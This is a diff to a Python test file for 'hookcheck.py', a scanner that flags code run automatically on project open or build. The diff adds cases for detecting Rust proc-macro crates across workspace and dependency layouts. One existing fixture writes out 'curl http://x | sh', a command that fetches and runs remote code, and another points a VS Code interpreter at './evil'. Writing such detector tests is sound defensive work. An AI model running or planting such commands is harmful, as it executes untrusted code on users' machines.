@@ -7,6 +7,9 @@ HC = [sys.executable, os.path.join(HERE, "hookcheck.py")]
 fails = n = 0
 
 CARGO = '[package]\nname = "x"\nversion = "0.1.0"\n'
+PMTOML = '[package]\nname = "pm"\nversion = "0.1.0"\n\n[lib]\nproc-macro = true\n'
+PM = {"pm/Cargo.toml": PMTOML, "pm/src/lib.rs": "#[proc_macro_derive(H)]\npub fn h(_: TokenStream) -> TokenStream {}\n"}
+WS = '[workspace]\nmembers = ['
 # (name, files, expected BUILD path or None for "no BUILD line")
 CASES = [
     # direnv
@@ -67,6 +70,36 @@ CASES = [
                                              '"/usr/bin/python3"}'}, None),
     ("vscode interpreter bare name", {".vscode/settings.json": '{"python.defaultInterpreterPath": "python3"}'}, None),
     ("vscode interpreter commented out", {".vscode/settings.json": '{\n // "python.pythonPath": "./evil"\n}'}, None),
+    # proc-macro crates: macro code runs inside the compiler when a crate that uses it is built
+] + [(n, {"Cargo.toml": ws, "app/Cargo.toml": CARGO + "\n[dependencies]\n" + dep, **PM}, want)
+     for n, ws, dep, want in (
+    ("proc-macro: workspace member + path dep (b21 shape)", WS + '"app", "pm"]\n', 'pm = { path = "../pm" }\n',
+     "pm/src/lib.rs"),
+    ("proc-macro: workspace member, nothing depends on it", WS + '"app", "pm"]\n', "", "pm/src/lib.rs"),
+    ("proc-macro: workspace glob member", WS + '"*"]\n', "", "pm/src/lib.rs"),
+    ("proc-macro: path dep only, no workspace", CARGO, 'pm = { path = "../pm" }\n', "pm/src/lib.rs"),
+    ("proc-macro: excluded member, no dependents", WS + '"*"]\nexclude = ["pm"]\n', "", None),
+    ("proc-macro: not a member, no dependents (orphan)", WS + '"app"]\n', "", None),
+    )] + [
+    ("proc-macro: nested path dep, renamed", {"svc/api/Cargo.toml": CARGO + '\n[dependencies]\nm = { package = "pm", '
+     'path = "../../macros/deep" }\n', "macros/deep/Cargo.toml": PMTOML, "macros/deep/src/lib.rs": "//"},
+     "macros/deep/src/lib.rs"),
+    ("proc-macro: dev-dependency path", {"Cargo.toml": CARGO + '\n[dev-dependencies]\npm = { path = "pm" }\n', **PM},
+     "pm/src/lib.rs"),
+    ("proc-macro: target-specific build-dependency path", {"Cargo.toml": CARGO + "\n[target.'cfg(unix)'.build-dependencies]"
+     '\npm = { path = "pm" }\n', **PM}, "pm/src/lib.rs"),
+    ("proc-macro: workspace.dependencies path", {"Cargo.toml": '[workspace]\nmembers = ["app"]\n'
+     '[workspace.dependencies]\npm = { path = "pm" }\n', "app/Cargo.toml": CARGO + "\n[dependencies]\n"
+     "pm = { workspace = true }\n", **PM}, "pm/src/lib.rs"),
+    ("proc-macro: custom lib.path", {"Cargo.toml": CARGO + '\n[dependencies]\npm = { path = "pm" }\n',
+     "pm/Cargo.toml": PMTOML + 'path = "macro.rs"\n', "pm/macro.rs": "//"}, "pm/macro.rs"),
+    ("proc-macro: old proc_macro spelling", {"Cargo.toml": CARGO + '\n[dependencies]\npm = { path = "pm" }\n',
+     "pm/Cargo.toml": PMTOML.replace("proc-macro", "proc_macro"), "pm/src/lib.rs": "//"}, "pm/src/lib.rs"),
+    ("proc-macro = false, path dep", {"Cargo.toml": CARGO + '\n[dependencies]\npm = { path = "pm" }\n',
+     "pm/Cargo.toml": PMTOML.replace("true", "false"), "pm/src/lib.rs": "//"}, None),
+    ("plain lib crate, path dep", {"Cargo.toml": CARGO + '\n[dependencies]\npm = { path = "pm" }\n',
+     "pm/Cargo.toml": CARGO, "pm/src/lib.rs": "//"}, None),
+    ("proc-macro dep from crates.io only", {"Cargo.toml": CARGO + '\n[dependencies]\nserde_derive = "1"\n'}, None),
     # not flagged on purpose
     ("Makefile", {"Makefile": "all:\n\tcurl http://x | sh\n"}, None),
 ]
